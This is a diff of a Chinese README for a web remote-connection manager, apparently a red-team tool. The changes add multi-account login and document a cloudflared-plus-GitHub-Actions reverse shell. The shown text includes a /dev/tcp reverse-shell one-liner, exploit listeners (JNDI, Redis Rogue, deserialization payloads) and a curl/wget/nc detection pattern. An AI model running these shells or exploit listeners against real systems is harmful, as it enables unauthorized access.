@@ -40,7 +40,7 @@ docker run -d --name remote-connect-manager \
   hktalent/remote-connect-manager:latest
 ```
 
-打开 <http://localhost:8088> 即用；配置、密钥、截图与 Web Netcat 载荷都落在挂载的 `./data`。
+打开 <http://localhost:8088>，**第一次访问会让你创建管理员帐号**（没有默认账号密码），创建后即可使用；配置、密钥、截图与 Web Netcat 载荷都落在挂载的 `./data`。
 
 ## 项目介绍
 
@@ -48,7 +48,7 @@ docker run -d --name remote-connect-manager \
 
 - 后端 Go（Gin + gorilla/websocket），用 `golang.org/x/crypto/ssh` 直连 SSH，用 noVNC 协议代理 VNC，用 Guacamole 协议经 `guacd` 连接 RDP 与 Telnet。
 - 前端纯静态（xterm.js / noVNC / guacamole-common-js），全部依赖本地化到 `web/vendor/`，通过 `embed.FS` 打进二进制，离线可用。
-- 配置与密钥以 JSON 形式落盘到 `data/`，截图存 `data/screenshots/`，直接挂载卷即可迁移备份。
+- 配置与密钥以 JSON 形式落盘到 `data/workspaces/<帐号ID>/`（多帐号隔离），截图存同目录 `screenshots/`，直接挂载卷即可迁移备份。
 - 一份代码三种用法：**桌面版**（`--desktop`，自动开应用窗口）、**命令行/服务模式**（默认 `:8080`）、**Docker**（`docker-compose.yml`）。
 
 ## 功能介绍
@@ -262,6 +262,65 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 - `NETCAT_PUBLIC_HOST`：生成 LDAP 的 `javaCodeBase` 用的对外主机，默认 `127.0.0.1`；容器/局域网打靶时在 `.env` 或环境里设成目标机能访问到的本机 IP，例如 `NETCAT_PUBLIC_HOST=192.168.0.123`。
 - Docker 部署已映射 `8888 / 6379 / 1389 / 8090 / 1099` 与 `9000-9010`，换端口时同步改 `docker-compose.yml`。
 
+### 云隧道回连 Shell（cloudflared + GitHub Actions）
+
+把公网域名（默认 `rsh.51pwn.com`）经 cloudflared 映射到本机监听端口，用本地 GitHub 账号自动创建一个公开仓库，推送 tag 触发 Actions runner 以 pty 运行 `bash -li` 回连；「云回连」面板会为每个回连自动弹出独立网页终端，`vi` / `top` / `more` 的快捷键、颜色与行列宽度和 SSH 登录一致。
+
+![云回连面板：一键启动后的网页终端](img/rsh-demo.png)
+
+**cloudflared 本地配置（不涉及任何密钥 / 证书内容）**
+
+1. 在面板里启动本机监听（默认 `0.0.0.0:4433`；cloudflared 与本程序同机时可改成 `127.0.0.1`）。
+2. 命名隧道加 DNS 路由：`cloudflared tunnel route dns <隧道名> rsh.51pwn.com`；在 `config.yml` 的 ingress 里、`http_status:404` 之前加入：
+
+   ```yaml
+   - hostname: rsh.51pwn.com
+     service: tcp://127.0.0.1:4433
+   ```
+
+   cloudflared 跑在 Docker 里时，回源地址改成 `tcp://host.docker.internal:4433`，并保证宿主机 4433 可达。
+3. 自测：`cloudflared access tcp --hostname rsh.51pwn.com --url 127.0.0.1:4433`，另开终端 `nc 127.0.0.1 4433`。
+4. 临时测试也可以直接 `cloudflared tunnel --url tcp://127.0.0.1:4433`，把输出域名填回面板；快速隧道域名随机、不保证稳定。
+
+**GitHub 侧**：面板里填账号 / 仓库（留空自动随机）后点「创建项目并推送 tag」，工作流会自动安装 cloudflared、经隧道回连；多个 runner 同时运行会得到多个互不干扰的网页终端。启用 Cloudflare Access 时，在仓库 Secrets 配置 `CF_ACCESS_CLIENT_ID` / `CF_ACCESS_CLIENT_SECRET`。
+
+**临时仓库自动清理**：勾选「关闭全部网页终端后自动删除临时仓库」后，最后一个网页终端关闭时会调用 GitHub API 删除这个临时项目——只删除本功能创建、并记录了来源的仓库，不会碰你其它仓库。临时仓库只包含 `.github/workflows/*` 与 pty 回连脚本，不含任何令牌、证书或 tunnel 凭据。
+
+> 回连入口没有额外鉴权，请给该域名配置 Cloudflare Access 服务令牌或限制来源；公开仓库里只有工作流与 pty 脚本，用完请删除仓库并停止监听。
+
+**本程序跑在 Docker 里时（gh / cloudflared 在容器外执行）**
+
+镜像里不装 `gh` 和 `cloudflared`，这两样通常装在宿主机或宿主机上的另一个容器里。面板「gh / cloudflared 执行位置」支持两种模式：
+
+- `本机`：当前环境里直接有 `gh` / `cloudflared`（裸机运行，或镜像里自己装过）。
+- `docker exec 外部容器`：本程序通过 `docker exec` 使用指定容器里的命令与凭据。前置条件：
+  1. `docker-compose.yml` 已挂载 `/var/run/docker.sock`（默认已加；镜像内已带 docker CLI）；
+  2. 宿主机上有一个装了 `gh` 和 `cloudflared`、并且已经 `gh auth login` 的容器（例如 `docker run -d --name kali-gh ... sleep infinity`）；
+  3. 面板里填这个容器名，然后点「保存配置」。状态区会显示容器是否可达、gh 是否登录。
+
+外部容器里的 cloudflared 要回源到本程序的监听端口，`127.0.0.1` 指向的是它自己，必须用宿主机地址：
+
+```yaml
+- hostname: rsh.51pwn.com
+  service: tcp://host.docker.internal:4433
+```
+
+`docker-compose.yml` 已带 `extra_hosts: host.docker.internal:host-gateway`，宿主机 4433 也已映射到本容器。若外部容器是 Linux 且不认识 `host.docker.internal`，改成宿主机局域网 IP。
+
+仓库的创建、写工作流、建 tag、删除全部走 `gh api`（不再依赖本地 git 目录），所以无论命令在本机还是外部容器执行都能用。
+
+### 团队多帐号（管理员 / 普通帐号 / 工作区隔离）
+
+程序内置多帐号：第一次打开页面会让你**创建管理员帐号**（管理员只由你自己在页面上创建，没有内置账号密码），之后旧版本的所有配置（连接、密钥、脚本、截图）会自动迁移到管理员工作区。
+
+- **登录 / 退出**：未登录时所有接口都返回 401，页面只显示登录框；顶栏显示当前帐号与角色，「退出」会清掉会话 Cookie。
+- **管理员添加普通帐号**：顶栏「帐号管理」里填用户名（2-32 位字母数字）与初始密码（至少 6 位），可选「普通帐号 / 管理员」，还可以勾选**共享我的工作区**。
+- **普通帐号功能不受限**：SSH / VNC / RDP / Telnet / SFTP / 端口转发 / 应急脚本 / 网络监听 / 云回连都能用，只是看不到「帐号管理」。
+- **工作区隔离**：每个帐号有自己的 `data/workspaces/<帐号ID>/`，里面是 `connections.db`、`keys/`、`scripts.json`、`screenshots/`；不同帐号之间互相看不到、也引用不到对方的连接与密钥。勾选「共享我的工作区」的帐号直接读写管理员的工作区，适合给同事开共用环境（共享即同权，慎用）。
+- **帐号管理**：停用 / 启用、重置密码（改完对方旧会话立即失效）、切换共享或独立工作区、删除帐号。不能删自己、不能删最后一个管理员，仍被他人共享的工作区也不能删；删除帐号不会删掉磁盘上的数据文件。
+- **共享运行服务**：Web Netcat 监听与「云回连」是进程级单例（一个端口只能被占一次），所有已登录帐号都能看到，属于团队共享资源。
+- **落盘与安全**：帐号库 `data/users.json`，密码用 PBKDF2-HMAC-SHA256 加盐存储；会话令牌只在内存 + HttpOnly Cookie 中，进程重启需要重新登录。程序本身不带 TLS，公网部署请在前面套反向代理。
+
 ### 应急排查脚本
 
 一个可在线编辑的脚本中心：把只读的排查命令一键推送到任意 SSH 连接执行，输出直接回显在页面里。脚本是纯文本，支持 `sh` / `bash` / `python3` / `perl`，参数框会作为位置参数 `$1` 传入（例如扫描根目录）。
@@ -270,7 +329,7 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 - **监听端口与进程**（`sh`）：`ss -tulnp` → `netstat` → `lsof` 逐级降级，再把每个 pid 反查成可执行文件路径、运行用户与完整命令行；macOS/BSD 没有 `/proc`，自动改用 `lsof` + `ps`。
 - **持久化项检查**（`sh`）：`authorized_keys`（含权限与修改时间）、crontab、近 30 天新增的 systemd 单元、`rc.local` / `ld.so.preload` / `profile.d`，以及用户级自启动里命中 `curl|wget|base64|nc` 的可疑项。
 - **编辑**：左侧是脚本列表（内置脚本带 `builtin` 标记），保存即新建或更新当前脚本；内置脚本可以「恢复默认」但不能删除，「删除」只对自定义脚本生效。超时按脚本单独设置（默认 120 秒，上限 1800 秒），输出上限 4MB。
-- **落盘**：`data/scripts.json`。内置脚本带版本号，代码升级时会自动刷新；你自己写的脚本不会被覆盖。
+- **落盘**：`data/workspaces/<帐号ID>/scripts.json`（按帐号隔离）。内置脚本带版本号，代码升级时会自动刷新；你自己写的脚本不会被覆盖。
 
 ### 命令片段（SSH 会话工具栏 ⚡）
 
@@ -359,6 +418,7 @@ SSH 会话里点 `🕸`，程序会在该主机上只读采集实时连接（`ho
 - **文件双向传输**：SSH 支持拖拽 / 粘贴上传、面板下载、拖出到桌面与整目录同步；RDP 通过共享盘同样能双向取文件。
 - **剪贴板贯通**：文本可双向同步，终端选区能直接复制到系统剪贴板，粘贴也不需要右键菜单。
 - **单二进制 + 内嵌前端**：`go build` 出一个可执行文件，前端资源打包在二进制内。
+- **可团队共用**：多帐号体系（管理员创建普通帐号、PBKDF2 密码哈希、按帐号隔离连接 / 密钥 / 脚本 / 截图），也可按帐号选择共享管理员工作区。
 
 ## 技术栈
 
@@ -371,7 +431,7 @@ SSH 会话里点 `🕸`，程序会在该主机上只读采集实时连接（`ho
 | RDP | Guacamole 协议隧道 + `guacd` 1.5.5 |
 | Telnet | Guacamole 协议隧道 + `guacd` 1.5.5（终端渲染） |
 | 前端 | 原生 JS、xterm.js 5.3（含 canvas 渲染器用于截图）、noVNC、guacamole-common-js |
-| 存储 | JSON 文件（`data/connections.db`）+ 截图文件（`data/screenshots/`） |
+| 存储 | 帐号与工作区：`data/users.json` + `data/workspaces/<帐号ID>/`（JSON 文件 + 截图文件） |
 | 部署 | Docker 多阶段构建 + docker compose |
 
 ## 目录结构
@@ -380,7 +440,8 @@ SSH 会话里点 `🕸`，程序会在该主机上只读采集实时连接（`ho
 remote-connect-manager/
 ├── main.go                     # 路由、embed 前端、启动时自动导入 ~/.ssh 密钥
 ├── internal/
-│   ├── config/                 # 连接配置 CRUD（JSON 持久化）
+│   ├── auth/                   # 多帐号：登录会话、帐号管理、工作区隔离
+│   ├── config/                 # 连接配置 CRUD（JSON 持久化，按工作区隔离）
 │   ├── keys/                   # 密钥库：扫描、生成、导入、编辑、加载签名器
 │   ├── ssh/                    # SSH WebSocket + PTY 透传
 │   ├── sftp/                   # SFTP 文件管理 API（列表 / 上传 / 下载 / 建目录 / 删除）
@@ -536,6 +597,7 @@ compose 会拉起两个容器：
 | `NETCAT_PUBLIC_HOST` | Web Netcat 种子监听里 LDAP `javaCodeBase` 的对外主机，取自 `.env`（默认 `127.0.0.1`，打靶时改成目标机能访问的 IP） |
 | `8888 / 6379 / 1389 / 8090 / 1099` | 内置 exp 监听：反弹 shell / Redis Rogue / LDAP-JNDI / JNDI CodeBase / RMI，换端口时两边同步改 |
 | `9000-9010` | Web Netcat 通用监听区间，自己新建的监听只有落在这个区间（或照样补映射）才能从宿主机访问 |
+| `4433` | 云隧道回连 Shell 的本机监听端口，需与 `data/rsh.json` 一致 |
 | `host.docker.internal:host-gateway` | 让容器能访问宿主机上的虚拟机 / 端口转发 |
 
 改端口只需改 compose 里的 `"8088:8080"` 左侧，例如 `"9090:8080"`。
@@ -568,7 +630,7 @@ $env:PORT=9090; .\remote-connect-manager.exe
 
 独立运行的注意事项：
 
-- **数据目录跟随工作目录**：`data/connections.db`、`data/keys/`、`data/screenshots/` 都相对于启动时的当前目录。建议在固定目录里启动（Windows 快捷方式需设置「起始位置」），迁移时拷 `data/` 即可。
+- **数据目录跟随工作目录**：`data/users.json`、`data/workspaces/`（连接、密钥、截图、脚本）都相对于启动时的当前目录。建议在固定目录里启动（Windows 快捷方式需设置「起始位置」），迁移时拷 `data/` 即可。
 - **密钥来源**：会自动扫描 `$HOME/.ssh`（Windows 为 `C:\Users\<你>\.ssh`）；想扫描其它目录用 `SSH_SCAN_DIR` 指定。
 - **RDP 依赖 guacd**：SSH / VNC 开箱可用，RDP 需要本机或局域网内有 `guacd`：
 
@@ -595,7 +657,7 @@ GUACD_ADDR=127.0.0.1:4822 ./remote-connect-manager
 - 「生成新密钥」按名称生成一对新密钥；
 - 每个密钥可「复制公钥」（粘到目标机器 `~/.ssh/authorized_keys`）、「编辑」（改名 / 改内容）、「删除」。
 
-密钥文件实际存放在 `data/keys/`，来源目录可通过环境变量 `SSH_SCAN_DIR` 指定（默认依次尝试 `/host-ssh`、`$HOME/.ssh`）。
+密钥文件实际存放在 `data/workspaces/<帐号ID>/keys/`，来源目录可通过环境变量 `SSH_SCAN_DIR` 指定（默认依次尝试 `/host-ssh`、`$HOME/.ssh`）。
 
 ## 环境变量
 
@@ -611,25 +673,29 @@ GUACD_ADDR=127.0.0.1:4822 ./remote-connect-manager
 
 ### 数据目录
 
-所有运行时数据都在启动目录的 `data/` 下（Docker 部署时对应容器内 `/app/data`）：
+所有运行时数据都在启动目录的 `data/` 下（Docker 部署时对应容器内 `/app/data`）。多帐号的数据按工作区隔离：
 
 ```
 data/
-├── connections.db        # 连接配置，实际是 JSON 数组（不是 SQLite）
-├── keys/                 # 密钥库
-│   ├── id_rsa            # 私钥（文件名即密钥名）
-│   ├── id_rsa.pub        # 公钥
-│   └── .manifest.json    # 密钥来源记录：{ "id_rsa": "/Users/you/.ssh/id_rsa" }
-├── screenshots/          # 卡片背景图：<连接ID>_<纳秒时间戳>.jpg|png（每连接只保留最新一张）
-├── netcat.json           # Web Netcat 监听配置（端口、模式、规则、自动命令集）
-├── netcat-payloads/      # 规则 / CodeBase 引用的 payload（启动时从仓库 payloads/ 自动灌入）
-├── scripts.json          # 应急排查脚本（内置 + 自定义，执行输出只回传浏览器）
+├── users.json                  # 帐号库（PBKDF2 哈希，无明文密码）
+├── workspaces/                 # 每个帐号一个工作区
+│   └── <帐号ID>/
+│       ├── connections.db      # 连接配置，JSON 数组（不是 SQLite）
+│       ├── keys/               # 密钥库：私钥 / 公钥 / .manifest.json
+│       ├── scripts.json        # 应急排查脚本（内置 + 自定义）
+│       └── screenshots/        # 卡片背景图：<连接ID>_<纳秒>.jpg|png（每连接只留最新一张）
+├── cwd.json                    # 各 SSH 会话最后一次目录（按连接 ID）
+├── netcat.json                 # Web Netcat 监听配置（端口、模式、规则、自动命令集）
+├── netcat-payloads/            # 规则 / CodeBase 引用的 payload（启动时从仓库 payloads/ 自动灌入）
+└── rsh.json                    # 云回连配置（cloudflared / GitHub 建仓参数）
 ```
+
+`netcat.json` / `netcat-payloads/` / `rsh.json` 属于进程级共享服务，所有帐号共用，不按工作区拆分。
 
 项目根 `payloads/` 是随镜像发布的载荷源（`exp.so`、`Exploit.class`、`spark-rce.jar`、`cc1/cc6/cc9/cb1` 等），见「内置 Exp Payload」。
 
 
-### 连接配置（`data/connections.db`）
+### 连接配置（`data/workspaces/<帐号ID>/connections.db`）
 
 每次请求都会重新读取该文件，因此**直接编辑 JSON 也能生效**（改完刷新页面即可，无需重启）。格式：
 
@@ -662,14 +728,14 @@ data/
 | `host` / `port` | 目标地址；RDP 默认 3389，VNC 5900，SSH 22，Telnet 23 |
 | `username` | 登录用户（VNC 可留空） |
 | `auth_type` | `key` 或 `password`（SSH 生效） |
-| `key_name` | 引用 `data/keys/` 下的密钥名；私钥带口令时口令填在 `password` |
+| `key_name` | 引用同工作区 `keys/` 下的密钥名；私钥带口令时口令填在 `password` |
 | `password` | VNC / RDP / Telnet 密码，或 SSH 密钥口令 |
 | `width` / `height` / `security` | RDP / VNC 画面参数，缺省由服务端决定（1280×720、`any`） |
 | `color_depth` | RDP 色深：`24`（默认）/ `16`（推荐，省带宽）/ `8`（极速），分辨率不变只降颜色精度 |
 | `vnc_quality` | VNC 画质：`high` / `medium`（默认）/ `low`，映射 noVNC 的 `qualityLevel` 与 `compressionLevel` |
 | `screenshot` | 卡片背景图地址，由程序自动写入，不要手填 |
 
-> `data/connections.db` 里可能含明文密码，请当作敏感文件保护（Docker 部署时它落在宿主机 `./data`）。
+> `data/workspaces/<帐号ID>/connections.db` 里可能含明文密码，请当作敏感文件保护（Docker 部署时它落在宿主机 `./data`）。
 
 ### 密钥文件
 
@@ -695,8 +761,16 @@ data/
 
 ## API 一览
 
+除 `/api/auth/*` 外的所有 `/api/*` 与全部 `/ws/*` 都要求登录（会话 Cookie `rcm_session`，也支持 `Authorization: Bearer <token>`），数据按当前帐号的工作区隔离。
+
 | 方法 | 路径 | 说明 |
 | --- | --- | --- |
+| GET | `/api/auth/status` | 登录状态（`setup_required` / `authenticated` / `user`） |
+| POST | `/api/auth/setup` | 首次创建管理员帐号（仅无帐号时可用，成功后自动登录） |
+| POST | `/api/auth/login`、`/api/auth/logout` | 登录 / 退出 |
+| POST | `/api/auth/password` | 修改自己的密码（`old_password` / `new_password`） |
+| GET/POST | `/api/users` | 管理员：帐号列表 / 新增（`username`、`password`、`role`、`share`） |
+| PUT/DELETE | `/api/users/:id` | 管理员：停用启用 / 重置密码 / 切换共享工作区 / 删除 |
 | GET | `/api/connections` | 连接列表（不含密码 / 私钥） |
 | GET/POST | `/api/connections`、`/api/connections/:id` | 查询 / 新建 / 修改 / 删除配置 |
 | GET/POST | `/api/connections/:id/screenshot` | 取截图地址 / 上传截图（`{"data":"data:image/jpeg;base64,..."}`） |
